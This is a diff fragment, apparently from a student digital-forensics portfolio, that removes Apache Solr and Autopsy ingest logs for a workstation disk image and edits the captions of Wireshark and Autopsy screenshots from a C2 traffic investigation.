-2026-12-04 12:00:49.752 INFO  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.s.ManagedIndexSchema Upgraded to managed schema at /home/runner/.autopsy/cps6004/solr/configsets/AutopsyConfig/conf/managed-schema
-2026-12-04 12:00:49.755 INFO  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.s.ManagedIndexSchemaFactory After upgrading to managed schema, renamed the non-managed schema /home/runner/.autopsy/cps6004/solr/configsets/AutopsyConfig/conf/schema.xml to /home/runner/.autopsy/cps6004/solr/configsets/AutopsyConfig/conf/schema.xml.bak
-2026-12-04 12:00:49.755 INFO  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.c.CoreContainer Creating SolrCore 'stmarys_inc_2026_441_20261204_043653_20261204_043654' using configuration from configset /home/runner/.autopsy/cps6004/solr/configsets/AutopsyConfig, trusted=true
-2026-12-04 12:00:49.762 INFO  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.m.r.SolrJmxReporter JMX monitoring for 'solr.core.stmarys_inc_2026_441_20261204_043653_20261204_043654' (registry 'solr.core.stmarys_inc_2026_441_20261204_043653_20261204_043654') enabled at server: com.sun.jmx.mbeanserver.JmxMBeanServer@2e8c1c9b
-2026-12-04 12:00:49.773 INFO  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.c.SolrCore [[stmarys_inc_2026_441_20261204_043653_20261204_043654] ] Opening new SolrCore at [/home/runner/.autopsy/cps6004/solr/stmarys_inc_2026_441_20261204_043653_20261204_043654], dataDir=[/home/runner/work/shamim-vai-project/shamim-vai-project/CPS6004-Forensic-Portfolio/cases/StMarys_INC_2026_441_2026_12_04_04_36_53/ModuleOutput/keywordsearch/data/solr8_schema2.3/]
-2026-12-04 12:00:49.867 INFO  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.r.XSLTResponseWriter xsltCacheLifetimeSeconds=5
-2026-12-04 12:00:50.024 INFO  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.u.UpdateHandler Using UpdateLog implementation: org.apache.solr.update.UpdateLog
-2026-12-04 12:00:50.024 INFO  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.u.UpdateLog Initializing UpdateLog: dataDir= defaultSyncLevel=FLUSH numRecordsToKeep=100 maxNumLogsToKeep=10 numVersionBuckets=65536
-2026-12-04 12:00:50.028 INFO  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.u.CommitTracker Hard AutoCommit: if uncommitted for 300000ms; 
-2026-12-04 12:00:50.028 INFO  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.u.CommitTracker Soft AutoCommit: disabled
-2026-12-04 12:00:50.064 INFO  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.r.ManagedResourceStorage File-based storage initialized to use dir: /home/runner/.autopsy/cps6004/solr/configsets/AutopsyConfig/conf
-2026-12-04 12:00:50.069 INFO  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.h.c.SpellCheckComponent Initializing spell checkers
-2026-12-04 12:00:50.072 INFO  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.s.DirectSolrSpellChecker init: {name=default,field=name,classname=solr.DirectSolrSpellChecker,distanceMeasure=internal,accuracy=0.5,maxQueryFrequency=0.01,maxEdits=2,minPrefix=1,maxInspections=5,minQueryLength=4}
-2026-12-04 12:00:50.076 INFO  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.h.c.QueryElevationComponent Loading QueryElevation from: /home/runner/.autopsy/cps6004/solr/configsets/AutopsyConfig/conf/elevate.xml
-2026-12-04 12:00:50.083 INFO  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.h.ReplicationHandler Commits will be reserved for 10000 ms
-2026-12-04 12:00:50.085 INFO  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.u.UpdateLog Could not find max version in index or recent updates, using new clock 1883646879423528960
-2026-12-04 12:00:50.088 INFO  (qtp1482246673-21) [   ] o.a.s.s.HttpSolrCall [admin] webapp=null path=/admin/cores params={loadOnStartup=false&transient=true&dataDir=/home/runner/work/shamim-vai-project/shamim-vai-project/CPS6004-Forensic-Portfolio/cases/StMarys_INC_2026_441_2026_12_04_04_36_53/ModuleOutput/keywordsearch/data/solr8_schema2.3&name=stmarys_inc_2026_441_20261204_043653_20261204_043654&action=CREATE&configSet=AutopsyConfig&wt=javabin&version=2} status=0 QTime=818
-2026-12-04 12:00:50.110 INFO  (searcherExecutor-15-thread-1-processing-x:stmarys_inc_2026_441_20261204_043653_20261204_043654) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.c.S.Request [stmarys_inc_2026_441_20261204_043653_20261204_043654]  webapp=null path=null params={q=static+firstSearcher+warming+in+solrconfig.xml&distrib=false&event=firstSearcher} hits=0 status=0 QTime=22
-2026-12-04 12:00:50.110 INFO  (searcherExecutor-15-thread-1-processing-x:stmarys_inc_2026_441_20261204_043653_20261204_043654) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.c.QuerySenderListener QuerySenderListener done.
-2026-12-04 12:00:50.111 INFO  (searcherExecutor-15-thread-1-processing-x:stmarys_inc_2026_441_20261204_043653_20261204_043654) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.h.c.SpellCheckComponent Loading spell index for spellchecker: default
-2026-12-04 12:00:50.111 INFO  (searcherExecutor-15-thread-1-processing-x:stmarys_inc_2026_441_20261204_043653_20261204_043654) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.h.c.SpellCheckComponent Loading spell index for spellchecker: wordbreak
-2026-12-04 12:00:50.114 INFO  (searcherExecutor-15-thread-1-processing-x:stmarys_inc_2026_441_20261204_043653_20261204_043654) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.c.SolrCore [stmarys_inc_2026_441_20261204_043653_20261204_043654]  Registered new searcher autowarm time: 0 ms
-2026-12-04 12:00:50.116 INFO  (qtp1482246673-23) [   ] o.a.s.s.HttpSolrCall [admin] webapp=null path=/admin/cores params={core=stmarys_inc_2026_441_20261204_043653_20261204_043654&action=STATUS&indexInfo=true&wt=javabin&version=2} status=0 QTime=25
-2026-12-04 12:00:50.129 INFO  (qtp1482246673-17) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.c.S.Request [stmarys_inc_2026_441_20261204_043653_20261204_043654]  webapp=/solr path=/select params={q=*:*&rows=0&wt=javabin&version=2} hits=0 status=0 QTime=1
-2026-12-04 12:00:50.147 INFO  (qtp1482246673-23) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.c.S.Request [stmarys_inc_2026_441_20261204_043653_20261204_043654]  webapp=/solr path=/select params={q=id:*_*&rows=0&wt=javabin&version=2} hits=0 status=0 QTime=13
-2026-12-04 12:00:55.604 INFO  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.m.SolrMetricManager Closing metric reporters for registry=solr.core.stmarys_inc_2026_441_20261204_043653_20261204_043654 tag=null
-2026-12-04 12:00:55.604 INFO  (qtp1482246673-21) [   x:stmarys_inc_2026_441_20261204_043653_20261204_043654] o.a.s.m.r.SolrJmxReporter Closing reporter [org.apache.solr.metrics.reporters.SolrJmxReporter@aecda37: rootName = null, domain = solr.core.stmarys_inc_2026_441_20261204_043653_20261204_043654, service url = null, agent id = null] for registry solr.core.stmarys_inc_2026_441_20261204_043653_20261204_043654/com.codahale.metrics.MetricRegistry@75720e4b
-2026-12-04 12:00:55.612 INFO  (qtp1482246673-21) [   ] o.a.s.c.SolrCore [stmarys_inc_2026_441_20261204_043653_20261204_043654]  CLOSING SolrCore org.apache.solr.core.SolrCore@3ec4f9f0
-2026-12-04 12:00:55.613 INFO  (qtp1482246673-21) [   ] o.a.s.m.SolrMetricManager Closing metric reporters for registry=solr.core.stmarys_inc_2026_441_20261204_043653_20261204_043654 tag=SolrCore@3ec4f9f0
-2026-12-04 12:00:55.614 INFO  (qtp1482246673-21) [   ] o.a.s.u.DirectUpdateHandler2 Committing on IndexWriter.close()  ... SKIPPED (unnecessary).
-2026-12-04 12:00:55.618 INFO  (qtp1482246673-21) [   ] o.a.s.s.HttpSolrCall [admin] webapp=null path=/admin/cores params={deleteInstanceDir=false&core=stmarys_inc_2026_441_20261204_043653_20261204_043654&deleteDataDir=false&action=UNLOAD&indexInfo=true&wt=javabin&version=2&deleteIndex=false} status=0 QTime=15
-2026-12-04 12:00:55.761 INFO  (ShutdownMonitor) [   ] o.e.j.s.AbstractConnector Stopped ServerConnector@906d29b{HTTP/1.1, (http/1.1, h2c)}{0.0.0.0:23232}
-2026-12-04 12:00:55.761 INFO  (ShutdownMonitor) [   ] o.e.j.s.session node0 Stopped scavenging
-2026-12-04 12:00:55.762 INFO  (ShutdownMonitor) [   ] o.a.s.c.CoreContainer Shutting down CoreContainer instance=1414924274
-2026-12-04 12:00:55.765 INFO  (ShutdownMonitor) [   ] o.a.s.m.SolrMetricManager Closing metric reporters for registry=solr.node tag=null
-2026-12-04 12:00:55.765 INFO  (ShutdownMonitor) [   ] o.a.s.m.r.SolrJmxReporter Closing reporter [org.apache.solr.metrics.reporters.SolrJmxReporter@404db674: rootName = null, domain = solr.node, service url = null, agent id = null] for registry solr.node/com.codahale.metrics.MetricRegistry@5479587f
-2026-12-04 12:00:55.767 INFO  (ShutdownMonitor) [   ] o.a.s.m.SolrMetricManager Closing metric reporters for registry=solr.jvm tag=null
-2026-12-04 12:00:55.767 INFO  (ShutdownMonitor) [   ] o.a.s.m.r.SolrJmxReporter Closing reporter [org.apache.solr.metrics.reporters.SolrJmxReporter@d5556bf: rootName = null, domain = solr.jvm, service url = null, agent id = null] for registry solr.jvm/com.codahale.metrics.MetricRegistry@320b8c50
-2026-12-04 12:00:55.768 INFO  (ShutdownMonitor) [   ] o.a.s.m.SolrMetricManager Closing metric reporters for registry=solr.jetty tag=null
-2026-12-04 12:00:55.768 INFO  (ShutdownMonitor) [   ] o.a.s.m.r.SolrJmxReporter Closing reporter [org.apache.solr.metrics.reporters.SolrJmxReporter@791c12e3: rootName = null, domain = solr.jetty, service url = null, agent id = null] for registry solr.jetty/com.codahale.metrics.MetricRegistry@2703d172
-2026-12-04 12:00:55.780 INFO  (ShutdownMonitor) [   ] o.e.j.s.h.ContextHandler Stopped o.e.j.w.WebAppContext@1eb6749b{/solr,null,STOPPED}{/opt/autopsy/autopsy-4.23.1/autopsy/solr/server/solr-webapp/webapp}
-===== /opt/autopsy/autopsy-4.23.1/autopsy/solr/server/logs/solr_slow_requests.log =====
-
-===== Autopsy case logs =====
-/home/runner/work/shamim-vai-project/shamim-vai-project/CPS6004-Forensic-Portfolio/cases/StMarys_INC_2026_441_2026_12_04_04_36_53/Log/autopsy.log.0
-/home/runner/work/shamim-vai-project/shamim-vai-project/CPS6004-Forensic-Portfolio/cases/StMarys_INC_2026_441_2026_12_04_04_36_53/Log/autopsy.log.1
-/home/runner/work/shamim-vai-project/shamim-vai-project/CPS6004-Forensic-Portfolio/cases/StMarys_INC_2026_441_2026_12_04_04_36_53/Log/autopsy.log.2
-/home/runner/work/shamim-vai-project/shamim-vai-project/CPS6004-Forensic-Portfolio/cases/StMarys_INC_2026_441_2026_12_04_04_36_53/Log/autopsy.log.3
-/home/runner/work/shamim-vai-project/shamim-vai-project/CPS6004-Forensic-Portfolio/cases/StMarys_INC_2026_441_2026_12_04_04_36_53/Log/autopsy.log.4
-/home/runner/work/shamim-vai-project/shamim-vai-project/CPS6004-Forensic-Portfolio/cases/StMarys_INC_2026_441_2026_12_04_04_36_53/Log/autopsy.log.5
-/home/runner/work/shamim-vai-project/shamim-vai-project/CPS6004-Forensic-Portfolio/cases/StMarys_INC_2026_441_2026_12_04_04_36_53/Log/autopsy.log.6
-/home/runner/work/shamim-vai-project/shamim-vai-project/CPS6004-Forensic-Portfolio/cases/StMarys_INC_2026_441_2026_12_04_04_36_53/Log/autopsy.log.7
-/home/runner/work/shamim-vai-project/shamim-vai-project/CPS6004-Forensic-Portfolio/cases/StMarys_INC_2026_441_2026_12_04_04_36_53/Log/autopsy.log.8
-/home/runner/work/shamim-vai-project/shamim-vai-project/CPS6004-Forensic-Portfolio/cases/StMarys_INC_2026_441_2026_12_04_04_36_53/Log/autopsy.log.9
-===== /home/runner/work/shamim-vai-project/shamim-vai-project/CPS6004-Forensic-Portfolio/cases/StMarys_INC_2026_441_2026_12_04_04_36_53/Log/autopsy.log.0 =====
-WARNING: Microsoft Edge files found, unable to parse on Non-Windows system
-SEVERE: Error parsing prefetch files
-WARNING: Thumbcache only Supported on Windows Platform.
-INFO: Finished all ingest tasks for tier 0 of ingest job (data source = Task3_Workstation_Image.dd, data source object ID = 1, job ID = 0)
-INFO: Finished all ingest tasks for tier 1 of ingest job (data source = Task3_Workstation_Image.dd, data source object ID = 1, job ID = 0)
-INFO: Finished all ingest tasks for ingest job (data source = Task3_Workstation_Image.dd, data source object ID = 1, job ID = 0)
-INFO: Ingest job 0 completed at 1796385653593
-===== /home/runner/work/shamim-vai-project/shamim-vai-project/CPS6004-Forensic-Portfolio/cases/StMarys_INC_2026_441_2026_12_04_04_36_53/Log/autopsy.log.1 =====
-===== /home/runner/work/shamim-vai-project/shamim-vai-project/CPS6004-Forensic-Portfolio/cases/StMarys_INC_2026_441_2026_12_04_04_36_53/Log/autopsy.log.2 =====
-WARNING: Microsoft Edge files found, unable to parse on Non-Windows system
-SEVERE: Error parsing prefetch files
-WARNING: Thumbcache only Supported on Windows Platform.
-INFO: Finished all ingest tasks for tier 0 of ingest job (data source = Task3_Workstation_Image.dd, data source object ID = 1, job ID = 0)
-INFO: Finished all ingest tasks for tier 1 of ingest job (data source = Task3_Workstation_Image.dd, data source object ID = 1, job ID = 0)
-INFO: Finished all ingest tasks for ingest job (data source = Task3_Workstation_Image.dd, data source object ID = 1, job ID = 0)
-INFO: Ingest job 0 completed at 1796381801767
-===== /home/runner/work/shamim-vai-project/shamim-vai-project/CPS6004-Forensic-Portfolio/cases/StMarys_INC_2026_441_2026_12_04_04_36_53/Log/autopsy.log.3 =====
-===== /home/runner/work/shamim-vai-project/shamim-vai-project/CPS6004-Forensic-Portfolio/cases/StMarys_INC_2026_441_2026_12_04_04_36_53/Log/autopsy.log.4 =====
-WARNING: Microsoft Edge files found, unable to parse on Non-Windows system
-SEVERE: Error parsing prefetch files
-WARNING: Thumbcache only Supported on Windows Platform.
-INFO: Finished all ingest tasks for tier 0 of ingest job (data source = Task3_Workstation_Image.dd, data source object ID = 1, job ID = 0)
-INFO: Finished all ingest tasks for tier 1 of ingest job (data source = Task3_Workstation_Image.dd, data source object ID = 1, job ID = 0)
-INFO: Finished all ingest tasks for ingest job (data source = Task3_Workstation_Image.dd, data source object ID = 1, job ID = 0)
-INFO: Ingest job 0 completed at 1796374981067
-===== /home/runner/work/shamim-vai-project/shamim-vai-project/CPS6004-Forensic-Portfolio/cases/StMarys_INC_2026_441_2026_12_04_04_36_53/Log/autopsy.log.5 =====
-===== /home/runner/work/shamim-vai-project/shamim-vai-project/CPS6004-Forensic-Portfolio/cases/StMarys_INC_2026_441_2026_12_04_04_36_53/Log/autopsy.log.6 =====
-WARNING: Microsoft Edge files found, unable to parse on Non-Windows system
-SEVERE: Error parsing prefetch files
-WARNING: Thumbcache only Supported on Windows Platform.
-INFO: Finished all ingest tasks for tier 0 of ingest job (data source = Task3_Workstation_Image.dd, data source object ID = 1, job ID = 0)
-INFO: Finished all ingest tasks for tier 1 of ingest job (data source = Task3_Workstation_Image.dd, data source object ID = 1, job ID = 0)
-INFO: Finished all ingest tasks for ingest job (data source = Task3_Workstation_Image.dd, data source object ID = 1, job ID = 0)
-INFO: Ingest job 0 completed at 1796374452331
-===== /home/runner/work/shamim-vai-project/shamim-vai-project/CPS6004-Forensic-Portfolio/cases/StMarys_INC_2026_441_2026_12_04_04_36_53/Log/autopsy.log.7 =====
-===== /home/runner/work/shamim-vai-project/shamim-vai-project/CPS6004-Forensic-Portfolio/cases/StMarys_INC_2026_441_2026_12_04_04_36_53/Log/autopsy.log.8 =====
-SEVERE: Error starting Android Analyzer (aLEAPP) ingest module for job 0
-INFO: Finished all ingest tasks for tier 0 of ingest job (data source = Task3_Workstation_Image.dd, data source object ID = 1, job ID = 0)
-SEVERE: Error starting iOS Analyzer (iLEAPP) ingest module for job 0
-SEVERE: Error starting YARA Analyzer ingest module for job 0
-SEVERE: Ingest job 0 could not be started
-SEVERE: Android Analyzer (aLEAPP) ingest module startup error for Task3_Workstation_Image.dd
-SEVERE: iOS Analyzer (iLEAPP) ingest module startup error for Task3_Workstation_Image.dd
-SEVERE: YARA Analyzer ingest module startup error for Task3_Workstation_Image.dd
-SEVERE: Failed to analyze data source due to ingest job startup error
-SEVERE: Error running ingest on data source 
-INFO: Finished all ingest tasks for tier 1 of ingest job (data source = Task3_Workstation_Image.dd, data source object ID = 1, job ID = 0)
-INFO: Finished all ingest tasks for ingest job (data source = Task3_Workstation_Image.dd, data source object ID = 1, job ID = 0)
-INFO: Ingest job 0 cancelled at 1796374009522
-===== /home/runner/work/shamim-vai-project/shamim-vai-project/CPS6004-Forensic-Portfolio/cases/StMarys_INC_2026_441_2026_12_04_04_36_53/Log/autopsy.log.9 =====
-
 ~~~
 
 ## Appendix C. Genuine application screenshots
 
-**Wireshark — C2 endpoint filter**
+**Wireshark 4.2.2 — C2 endpoint filter**
 
 ![Wireshark C2 endpoint filter](../screenshots/Wireshark_C2_beacon_filter.png)
 
-**Wireshark — upload endpoint filter**
+**Wireshark 4.2.2 — upload destination filter**
 
 ![Wireshark upload endpoint filter](../screenshots/Wireshark_upload_endpoint_filter.png)
 
-**Autopsy — native case open in application**
+**Autopsy 4.23.1 — native case open with the workstation image registered as a data source**
 
 ![Autopsy case open in GUI](../screenshots/Autopsy_case_open_in_gui.png)
 
